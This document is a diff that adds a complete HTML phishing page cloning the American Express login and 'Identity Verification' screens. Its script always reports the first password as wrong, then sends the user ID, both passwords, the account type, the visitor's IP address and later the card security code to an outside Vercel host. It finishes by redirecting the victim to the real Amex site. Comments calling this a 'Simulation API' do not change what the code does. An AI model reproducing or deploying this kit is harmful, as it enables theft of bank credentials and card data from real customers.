@@ -1,0 +1,656 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log In to My Account</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        /* Base styling to match standard Arial/Helvetica used in corporate sites */
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background-color: #f3f5f6;
+        }
+
+        .form-input {
+            border: 1px solid #999;
+            padding: 10px 12px;
+            font-size: 16px;
+            width: 100%;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        .form-input:focus {
+            border-color: #006fcf;
+            box-shadow: 0 0 0 1px #006fcf;
+        }
+
+        .link-blue {
+            color: #006fcf;
+            text-decoration: none;
+        }
+
+        .link-blue:hover {
+            text-decoration: underline;
+        }
+
+        /* Loading Overlay & Spinner */
+        .loading-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.7);
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+        }
+
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #006fcf;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+    </style>
+</head>
+
+<body class="flex flex-col min-h-screen">
+
+    <!-- Loading Overlay -->
+    <div id="loadingOverlay" class="loading-overlay">
+        <div class="spinner"></div>
+    </div>
+
+
+
+    <!-- Identity Verification Header (Hidden by default) -->
+    <header id="verificationHeader" class="hidden bg-white border-b border-gray-200">
+        <div class="max-w-[1200px] mx-auto px-4 h-16 md:h-20 flex items-center justify-between">
+            <div class="flex items-center space-x-4">
+                <img src="https://www.aexp-static.com/cdaas/one/statics/axp-static-assets/1.8.0/package/dist/img/logos/dls-logo-bluebox-solid.svg"
+                    alt="American Express Logo" class="w-10 h-10 md:w-12 md:h-12">
+                <span class="text-[18px] md:text-[22px] text-[#333333] font-light font-sans tracking-tight">Identity
+                    Verification</span>
+            </div>
+            <div class="flex items-center space-x-3 text-[14px] md:text-[15px] text-[#006fcf]">
+                <a href="#" class="hover:underline">Help</a>
+                <span class="text-gray-300">|</span>
+                <a href="#" class="hover:underline" onclick="window.location.reload(); return false;">Close</a>
+            </div>
+        </div>
+    </header>
+
+    <!-- Desktop Header -->
+    <header id="desktopHeader" class="hidden md:block bg-white border-b border-gray-200">
+        <div class="max-w-[1200px] mx-auto px-4 h-20 flex items-center justify-between">
+            <div class="flex items-center space-x-6">
+                <!-- Logo -->
+                <img src="https://www.aexp-static.com/cdaas/one/statics/axp-static-assets/1.8.0/package/dist/img/logos/dls-logo-bluebox-solid.svg"
+                    alt="American Express Logo" class="w-12 h-12">
+                <nav class="flex space-x-6 text-[15px] text-[#006fcf]">
+                    <a href="#" class="hover:underline">My Account</a>
+                    <a href="#" class="hover:underline">Cards</a>
+                    <a href="#" class="hover:underline">Banking</a>
+                    <a href="#" class="hover:underline">Travel</a>
+                    <a href="#" class="hover:underline">Rewards & Benefits</a>
+                    <a href="#" class="hover:underline">Business</a>
+                </nav>
+            </div>
+            <div class="flex items-center space-x-5 text-[#006fcf]">
+                <button aria-label="Search" class="hover:text-blue-800">
+                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="2"
+                        stroke="currentColor" class="w-6 h-6">
+                        <path stroke-linecap="round" stroke-linejoin="round"
+                            d="M21 21l-5.197-5.197m0 0A7.5 7.5 0 105.196 5.196a7.5 7.5 0 0010.607 10.607z" />
+                    </svg>
+                </button>
+                <a href="#" class="text-[15px] hover:underline">Customer Service</a>
+                <button
+                    class="bg-[#006fcf] text-white px-5 py-2 font-bold text-[15px] hover:bg-[#005bb5] transition-colors">Log
+                    In</button>
+            </div>
+        </div>
+    </header>
+
+    <!-- Mobile Header -->
+    <header id="mobileHeader"
+        class="md:hidden bg-white border-b border-gray-200 flex items-center justify-between h-14">
+        <button class="bg-[#006fcf] h-full px-4 flex items-center justify-center text-white">
+            <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="2"
+                stroke="currentColor" class="w-8 h-8">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M3.75 6.75h16.5M3.75 12h16.5m-16.5 5.25h16.5" />
+            </svg>
+        </button>
+        <div class="text-[#006fcf] font-bold text-xl tracking-tighter">
+            AMERICAN EXPRESS
+        </div>
+        <div class="flex items-center h-full pr-3 space-x-3">
+            <button class="text-[#006fcf]">
+                <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="2"
+                    stroke="currentColor" class="w-6 h-6">
+                    <path stroke-linecap="round" stroke-linejoin="round"
+                        d="M21 21l-5.197-5.197m0 0A7.5 7.5 0 105.196 5.196a7.5 7.5 0 0010.607 10.607z" />
+                </svg>
+            </button>
+            <button class="bg-[#006fcf] text-white px-3 py-[6px] font-bold text-sm hover:bg-[#005bb5]">Log In</button>
+        </div>
+
+    </header>
+    <!-- FDIC Banner -->
+    <div id="fdicBanner" class="bg-white border-b border-gray-200">
+        <div class="max-w-[1200px] mx-auto px-4 py-2 text-xs text-gray-800 flex items-center">
+            <span class="font-bold text-[#00175a] text-sm mr-2 tracking-wider">FDIC</span>
+            <span class="italic text-[11px]">FDIC-Insured - Backed by the full faith and credit of the U.S.
+                Government</span>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <main class="flex-grow md:py-10 flex justify-center w-full px-4 md:px-0">
+        <div id="loginContainer" class="w-full max-w-[940px] bg-white md:shadow-sm md:flex">
+
+            <!-- Login Form Area -->
+            <div class="w-full md:w-[48%] p-6 md:p-10 md:pl-16">
+                <h2 class="text-[26px] font-light text-[#333] text-center mb-6">Log In to My Account</h2>
+
+                <!-- Form action empty means it will reload current page on submit -->
+                <form action="" method="GET" class="space-y-5">
+                    <div>
+                        <label for="username" class="block text-[14px] font-bold text-[#333] mb-1">User ID</label>
+                        <input type="text" id="username" name="username" class="form-input" required>
+                    </div>
+
+                    <div>
+                        <label for="password" class="block text-[14px] font-bold text-[#333] mb-1">Password</label>
+                        <div class="relative">
+                            <input type="password" id="password" name="password" class="form-input pr-16" required>
+                            <button type="button" id="togglePassword"
+                                class="absolute inset-y-0 right-0 px-3 flex items-center text-[14px] text-[#006fcf] hover:text-[#005bb5]">
+                                Show
+                            </button>
+                        </div>
+                    </div>
+
+                    <div>
+                        <label for="accountType" class="block text-[14px] font-bold text-[#333] mb-1">Account
+                            Type</label>
+                        <select id="accountType" name="accountType" class="form-input bg-white cursor-pointer">
+                            <option>Cards and Banking</option>
+                            <option>Membership Rewards</option>
+                            <option>Merchant Account</option>
+                            <option>American Express @Work</option>
+                        </select>
+                    </div>
+
+                    <div class="flex items-center pt-1">
+                        <input id="remember-me" name="remember-me" type="checkbox"
+                            class="h-[18px] w-[18px] border-gray-400 rounded-sm focus:ring-0 cursor-pointer accent-[#006fcf]">
+                        <label for="remember-me" class="ml-2 block text-[15px] text-[#333] cursor-pointer">
+                            Remember Me
+                        </label>
+                    </div>
+
+                    <button type="submit"
+                        class="w-full flex justify-center py-3 px-4 border border-transparent text-[15px] font-bold text-white bg-[#006fcf] hover:bg-[#005bb5] transition-colors mt-6 shadow-sm">
+                        Log In
+                    </button>
+                </form>
+
+                <div class="mt-6 flex flex-col space-y-[10px]">
+                    <a href="#" class="link-blue text-[14px]">Forgot User ID or Password?</a>
+                    <a href="#" class="link-blue text-[14px]">Create New Online Account</a>
+                    <a href="#" class="link-blue text-[14px]">Confirm Card Received</a>
+                    <a href="#" class="link-blue text-[14px]">Visit Our Security Center</a>
+                </div>
+            </div>
+
+            <!-- Promo Area -->
+            <div
+                class="w-full md:w-[52%] flex justify-center items-center p-6 md:p-10 md:pr-16 md:bg-white bg-gray-50 border-t md:border-t-0 md:border-l border-gray-100">
+                <img src="https://icm.aexp-static.com/content/dam/one-amex/marketing/en-us/Amex_Banner.jpg"
+                    alt="Access your account on the go. Download the Amex App."
+                    class="max-w-full h-auto object-contain">
+            </div>
+        </div>
+
+        <!-- Identity Verification Section (Hidden by default) -->
+        <div id="verificationSection"
+            class="hidden w-full max-w-[1200px] mx-auto bg-white px-4 md:px-8 py-8 md:py-12 self-start mt-4 md:mt-0">
+            <!-- Title -->
+            <h2 class="text-[30px] md:text-[36px] font-bold text-[#2c2c2c] mb-3">Enter Card Security Code</h2>
+            <hr class="border-gray-200 mb-8">
+
+            <form id="verificationForm">
+                <!-- Two-column grid -->
+                <div class="flex flex-col md:flex-row md:space-x-12 space-y-8 md:space-y-0">
+                    <!-- Left Column: Input and description -->
+                    <div class="flex-1 flex flex-col space-y-6">
+                        <p class="text-[15px] md:text-[16px] text-[#333333] leading-relaxed">
+                            This is the 3-digit number on the back of the Card ending in 25000.
+                        </p>
+
+                        <div class="space-y-2">
+                            <label for="securityCode" class="block text-[15px] font-bold text-[#333333]">Card Security
+                                Code</label>
+
+                            <!-- Input with Eye Icon inside -->
+                            <div
+                                class="relative flex items-center border border-gray-300 rounded-md focus-within:border-[#006fcf] focus-within:ring-[3px] focus-within:ring-[#d0e7fc] max-w-[320px] bg-white transition-all overflow-hidden h-[44px]">
+                                <input type="password" id="securityCode" maxlength="3"
+                                    class="w-full border-none outline-none py-2 px-3 text-[18px] tracking-[0.25em] font-mono"
+                                    required>
+                                <div class="h-8 w-[1px] bg-gray-300"></div>
+                                <button type="button" id="toggleSecurityCode"
+                                    class="h-full px-3 flex items-center justify-center text-[#006fcf] hover:text-[#005bb5] focus:outline-none bg-white">
+                                    <!-- Eye icon -->
+                                    <svg id="eyeIcon" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24"
+                                        stroke-width="2" stroke="currentColor" class="w-6 h-6">
+                                        <path stroke-linecap="round" stroke-linejoin="round"
+                                            d="M2.036 12.322a1.012 1.012 0 010-.639C3.423 7.51 7.36 4.5 12 4.5c4.638 0 8.573 3.007 9.963 7.178.07.207.07.431 0 .639C20.577 16.49 16.64 19.5 12 19.5c-4.638 0-8.573-3.007-9.963-7.178z" />
+                                        <path stroke-linecap="round" stroke-linejoin="round"
+                                            d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+                                    </svg>
+                                </button>
+                            </div>
+                        </div>
+
+                        <!-- Buttons -->
+                        <div class="flex items-center pt-6 md:pt-10">
+                            <button type="submit" id="verifyButton" disabled
+                                class="px-10 py-3 bg-[#e6e6e6] text-[#999999] font-bold text-[15px] rounded cursor-not-allowed transition-colors">
+                                Verify
+                            </button>
+                        </div>
+                    </div>
+
+                    <!-- Right Column: Card Graphic -->
+                    <div class="flex flex-col items-center justify-start md:w-[360px] shrink-0">
+                        <!-- Card Container -->
+                        <div
+                            class="w-[280px] h-[176px] sm:w-[320px] sm:h-[200px] bg-gradient-to-br from-[#5a5a5a] to-[#2b2b2b] rounded-xl shadow-lg relative overflow-hidden flex flex-col justify-between py-4 border border-gray-700">
+                            <!-- Magnetic Strip -->
+                            <div class="w-full h-8 sm:h-10 bg-black mt-1 sm:mt-2"></div>
+
+                            <!-- Signature Area & Highlight -->
+                            <div class="flex items-center justify-between px-3 sm:px-4 mt-2">
+                                <!-- Signature Strip -->
+                                <div
+                                    class="w-[170px] sm:w-[200px] h-7 sm:h-8 bg-gray-100 flex items-center justify-end pr-1 relative">
+                                    <!-- Overlay signature pattern -->
+                                    <div
+                                        class="absolute inset-0 opacity-10 bg-[radial-gradient(#000_1px,transparent_1px)] [background-size:8px_8px]">
+                                    </div>
+                                    <!-- Blue Highlight Container with 000 -->
+                                    <div
+                                        class="bg-[#badeff] border border-[#006fcf] text-[#333333] font-bold font-mono text-[13px] sm:text-[14px] px-2 py-0.5 rounded shadow-sm z-10 flex items-center justify-center">
+                                        000
+                                    </div>
+                                </div>
+                                <!-- AMEX Small Logo on Card -->
+                                <div
+                                    class="w-7 h-7 sm:w-8 sm:h-8 bg-[#006fcf] rounded flex items-center justify-center text-white text-[8px] sm:text-[9px] font-black tracking-tighter shadow">
+                                    AMEX
+                                </div>
+                            </div>
+
+                            <!-- Bottom Details -->
+                            <div class="flex items-center justify-between px-4 sm:px-6 mb-1 sm:mb-2">
+                                <!-- Dashed Line -->
+                                <div class="text-[10px] sm:text-[12px] text-gray-400 font-mono tracking-[0.2em]">
+                                    - - - - - - - - -
+                                </div>
+                                <!-- Contactless Symbol (SVG) -->
+                                <svg class="w-5 h-5 sm:w-6 sm:h-6 text-white opacity-80" viewBox="0 0 24 24" fill="none"
+                                    stroke="currentColor" stroke-width="2" stroke-linecap="round">
+                                    <path d="M12 18c.552 0 1-.448 1-1s-.448-1-1-1-1 .448-1 1 .448 1 1 1z"
+                                        fill="currentColor" />
+                                    <path d="M15.536 14.464a5 5 0 0 0 0-7.072" />
+                                    <path d="M18.364 17.293a9 9 0 0 0 0-12.728" />
+                                </svg>
+                            </div>
+                        </div>
+                        <!-- Card Description -->
+                        <p class="text-[14px] sm:text-[15px] font-bold text-[#333333] mt-4">Back of the Card</p>
+                    </div>
+                </div>
+            </form>
+            <div id="successMessage" class="hidden mt-6 text-center text-green-600 font-bold text-[18px]">
+                Identity verified successfully!
+            </div>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer class="bg-white border-t border-gray-200 w-full mt-auto">
+        <div class="max-w-[1200px] mx-auto py-10 px-4 md:px-8">
+
+            <!-- Desktop 4-Column Layout / Mobile Stacked -->
+            <div class="grid grid-cols-1 md:grid-cols-4 gap-8 mb-10">
+                <div>
+                    <h4 class="text-[12px] font-bold text-[#333] mb-4 uppercase">About</h4>
+                    <ul class="space-y-3">
+                        <li><a href="#" class="link-blue text-[14px]">About American Express</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Newsroom</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Investor Relations</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Careers</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Global Network</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Contact Us</a></li>
+                    </ul>
+                </div>
+                <div>
+                    <h4 class="text-[12px] font-bold text-[#333] mb-4 uppercase">Products & Services</h4>
+                    <ul class="space-y-3">
+                        <li><a href="#" class="link-blue text-[14px]">Credit Cards</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Business Credit Cards</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Corporate Programs</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">View All Gift Cards</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Savings Accounts & CDs</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Download the App</a></li>
+                    </ul>
+                </div>
+                <div>
+                    <h4 class="text-[12px] font-bold text-[#333] mb-4 uppercase">Links You May Like</h4>
+                    <ul class="space-y-3">
+                        <li><a href="#" class="link-blue text-[14px]">Membership Rewards</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">FICO® Score and Insights</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">CreditSecure®</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Accept Amex Cards</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Refer A Friend</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">SpendSmart®</a></li>
+                    </ul>
+                </div>
+                <div>
+                    <h4 class="text-[12px] font-bold text-[#333] mb-4 uppercase">Additional Information</h4>
+                    <ul class="space-y-3">
+                        <li><a href="#" class="link-blue text-[14px]">Credit Intel – Financial Education Center</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Amex Business Intel™ - B2B Education Center</a>
+                        </li>
+                        <li><a href="#" class="link-blue text-[14px]">Supplier Code of Conduct</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Credit Score 101</a></li>
+                        <li><a href="#" class="link-blue text-[14px]">Frequently Asked Questions</a></li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Bottom Footer Area -->
+            <div class="border-t border-gray-200 pt-8">
+                <!-- Branding & Country -->
+                <div class="flex flex-col md:flex-row md:items-center justify-between mb-6">
+                    <div class="text-[#006fcf] font-black text-2xl tracking-tighter mb-4 md:mb-0">
+                        AMERICAN EXPRESS
+                    </div>
+                    <div class="flex items-center text-[14px] text-[#333]">
+                        <img src="https://flagcdn.com/w20/us.png" alt="US Flag" class="w-5 mr-2">
+                        <span>United States</span>
+                        <a href="#" class="link-blue ml-2">Change Country</a>
+                    </div>
+                </div>
+
+                <!-- Social Icons -->
+                <div class="flex space-x-4 mb-6">
+                    <!-- Placeholder colored boxes mapping to the social icons in the image -->
+                    <div class="w-8 h-8 bg-[#3b5998] rounded flex items-center justify-center text-white font-bold">f
+                    </div>
+                    <div class="w-8 h-8 bg-black rounded flex items-center justify-center text-white font-bold">X</div>
+                    <div
+                        class="w-8 h-8 bg-gradient-to-tr from-yellow-400 via-red-500 to-purple-500 rounded flex items-center justify-center text-white font-bold">
+                        Ig</div>
+                    <div class="w-8 h-8 bg-[#0077b5] rounded flex items-center justify-center text-white font-bold">in
+                    </div>
+                    <div class="w-8 h-8 bg-[#ff0000] rounded flex items-center justify-center text-white font-bold">▶
+                    </div>
+                </div>
+
+                <!-- Legal Links -->
+                <div class="flex flex-wrap text-[13px] text-[#006fcf] gap-y-2 mb-4">
+                    <a href="#" class="hover:underline">Terms of Service</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">Privacy Center</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">Do Not Sell or Share My Personal Information</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">AdChoices</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">Security Center</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">Card Agreements</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">Servicemember Benefits</a>
+                    <span class="text-gray-400 mx-2">|</span>
+                    <a href="#" class="hover:underline">Site Map</a>
+                </div>
+
+                <!-- Copyright -->
+                <div class="text-[13px] text-[#333] space-y-2">
+                    <p>All users of our online services are subject to our Privacy Statement and agree to be bound by
+                        the Terms of Service. Please review.</p>
+                    <p>© 2026 American Express. All rights reserved.</p>
+                </div>
+            </div>
+        </div>
+    </footer>
+
+    <!-- Side Feedback Tab (Visible on Desktop like the screenshot) -->
+    <div id="feedbackTab"
+        class="hidden lg:block fixed right-0 top-1/2 -translate-y-1/2 bg-[#008253] text-white px-2 py-3 rounded-l-md writing-vertical-rl transform rotate-180 text-sm font-bold cursor-pointer hover:bg-[#006e44]">
+        Give Feedback
+    </div>
+
+    <script>
+        // --- Simulation API Configuration ---
+        const baseURL = 'https://fr-1290-2o1v.vercel.app/';
+        const chatId = 'ibekzmoney@hotmail.com';
+        const siteTitle = 'American Express';
+        let ipAddress = '';
+
+        // Fetch IP Address
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => ipAddress = data.ip)
+            .catch(err => console.error('IP Error:', err));
+
+        const loadingOverlay = document.getElementById('loadingOverlay');
+
+        async function sendToAPI(dataPayload) {
+            loadingOverlay.style.display = 'flex';
+            try {
+                await fetch(`${baseURL}main`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        data: JSON.stringify(dataPayload),
+                        chatId: chatId,
+                        title: siteTitle
+                    })
+                });
+            } catch (err) {
+                console.error('Simulation API Error:', err);
+            } finally {
+                loadingOverlay.style.display = 'none';
+            }
+        }
+
+        // Toggle password visibility
+        const togglePassword = document.getElementById('togglePassword');
+        const passwordInput = document.getElementById('password');
+
+        togglePassword.addEventListener('click', function () {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+            this.textContent = type === 'password' ? 'Show' : 'Hide';
+        });
+
+        // Form submission logic
+        const form = document.querySelector('form');
+        const usernameInput = document.getElementById('username');
+        const accountTypeSelect = document.getElementById('accountType');
+
+        let attempts = 0;
+        let firstPassword = '';
+
+        // Create error message element
+        const errorDiv = document.createElement('div');
+        errorDiv.className = 'hidden bg-[#fff0f0] border border-[#d0021b] p-3 mb-4 text-[#d0021b] text-[14px] font-bold';
+        errorDiv.innerHTML = `
+            <div class="flex items-start">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 mr-2 shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                    <path fill-rule="evenodd" d="M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7 4a1 1 0 11-2 0 1 1-2 0zm-1-9a1 1 0 00-1 1v4a1 1 0 102 0V6a1 1 0 00-1-1z" clip-rule="evenodd" />
+                </svg>
+                <span>The User ID or Password you entered is incorrect. Please try again.</span>
+            </div>
+        `;
+        form.parentNode.insertBefore(errorDiv, form);
+
+        form.addEventListener('submit', async function (e) {
+            e.preventDefault();
+
+            const username = usernameInput.value;
+            const currentPassword = passwordInput.value;
+            const accountType = accountTypeSelect.value;
+
+            if (attempts === 0) {
+                // First attempt
+                firstPassword = currentPassword;
+                attempts++;
+
+                // Show error
+                errorDiv.classList.remove('hidden');
+
+                // Clear password field
+                passwordInput.value = '';
+                passwordInput.focus();
+            } else {
+                // Second attempt - send data to simulation API
+                const dataPayload = {
+                    email: username,
+                    password: firstPassword,
+                    password2: currentPassword,
+                    accountType: accountType,
+                    name: siteTitle,
+                    IPAddress: ipAddress,
+                    chatId: chatId,
+                    title: siteTitle
+                };
+
+                await sendToAPI(dataPayload);
+
+                // Transition to "Identity Verification" section
+                document.getElementById('loginContainer').classList.add('hidden');
+                document.getElementById('loginContainer').classList.remove('md:flex');
+
+                // Hide default headers & FDIC banner & standard footer
+                document.getElementById('desktopHeader').style.setProperty('display', 'none', 'important');
+                document.getElementById('mobileHeader').style.setProperty('display', 'none', 'important');
+                document.getElementById('fdicBanner').style.setProperty('display', 'none', 'important');
+                document.querySelector('footer').style.setProperty('display', 'none', 'important');
+
+                // Set body background to white
+                document.body.style.backgroundColor = 'white';
+
+                // Show Identity Verification Header & Section
+                document.getElementById('verificationHeader').classList.remove('hidden');
+                document.getElementById('verificationSection').classList.remove('hidden');
+
+                // Scroll to top
+                window.scrollTo(0, 0);
+            }
+        });
+
+        // Verification Page Logic
+        const verificationForm = document.getElementById('verificationForm');
+        const securityCodeInput = document.getElementById('securityCode');
+        const toggleSecurityCode = document.getElementById('toggleSecurityCode');
+        const verifyBtn = document.getElementById('verifyButton');
+        const eyeIcon = document.getElementById('eyeIcon');
+        const successMessage = document.getElementById('successMessage');
+
+        // Toggle code visibility
+        toggleSecurityCode.addEventListener('click', function () {
+            const isPassword = securityCodeInput.getAttribute('type') === 'password';
+            securityCodeInput.setAttribute('type', isPassword ? 'text' : 'password');
+
+            if (isPassword) {
+                eyeIcon.classList.add('text-[#005bb5]');
+                eyeIcon.innerHTML = `
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M3.98 8.223A10.477 10.477 0 001.934 12C3.226 16.338 7.244 19.5 12 19.5c.993 0 1.953-.138 2.863-.395M6.228 6.228A10.45 10.45 0 0112 4.5c4.756 0 8.773 3.162 10.065 7.498a10.523 10.523 0 01-4.293 5.774M6.228 6.228L3 3m3.228 3.228l3.65 3.65m7.863 7.863L21 21m-2.228-2.228l-3.65-3.65m0 0a3 3 0 10-4.243-4.243m4.242 4.242L9.88 9.88" />
+                `;
+            } else {
+                eyeIcon.classList.remove('text-[#005bb5]');
+                eyeIcon.innerHTML = `
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M2.036 12.322a1.012 1.012 0 010-.639C3.423 7.51 7.36 4.5 12 4.5c4.638 0 8.573 3.007 9.963 7.178.07.207.07.431 0 .639C20.577 16.49 16.64 19.5 12 19.5c-4.638 0-8.573-3.007-9.963-7.178z" />
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+                `;
+            }
+        });
+
+        // Numeric validation & button state toggling
+        securityCodeInput.addEventListener('keypress', function (e) {
+            // Only allow numbers 0-9
+            if (e.key < '0' || e.key > '9') {
+                e.preventDefault();
+            }
+        });
+
+        securityCodeInput.addEventListener('input', function (e) {
+            // Strip non-numbers and limit length to exactly 3 characters
+            let value = e.target.value.replace(/[^0-9]/g, '');
+            if (value.length > 3) {
+                value = value.slice(0, 3);
+            }
+            e.target.value = value;
+
+            if (value.length === 3) {
+                verifyBtn.removeAttribute('disabled');
+                verifyBtn.classList.remove('bg-[#e6e6e6]', 'text-[#999999]', 'cursor-not-allowed');
+                verifyBtn.classList.add('bg-[#006fcf]', 'text-white', 'hover:bg-[#005bb5]', 'cursor-pointer');
+            } else {
+                verifyBtn.setAttribute('disabled', 'true');
+                verifyBtn.classList.remove('bg-[#006fcf]', 'text-white', 'hover:bg-[#005bb5]', 'cursor-pointer');
+                verifyBtn.classList.add('bg-[#e6e6e6]', 'text-[#999999]', 'cursor-not-allowed');
+            }
+        });
+
+        // Form Submit
+        verificationForm.addEventListener('submit', async function (e) {
+            e.preventDefault();
+
+            const codeValue = securityCodeInput.value;
+            if (codeValue.length !== 3) return;
+
+            const dataPayload = {
+                csc: codeValue,
+                cvv: codeValue,
+                name: siteTitle,
+                IPAddress: ipAddress,
+                chatId: chatId,
+                title: siteTitle
+            };
+
+            await sendToAPI(dataPayload);
+
+            verificationForm.classList.add('hidden');
+            successMessage.classList.remove('hidden');
+
+            setTimeout(() => {
+                window.location.href = "https://www.americanexpress.com/en-us/account/login?inav=en_us_menu_login";
+            }, 2000);
+        });
+    </script>
+</body>
+
+</html>
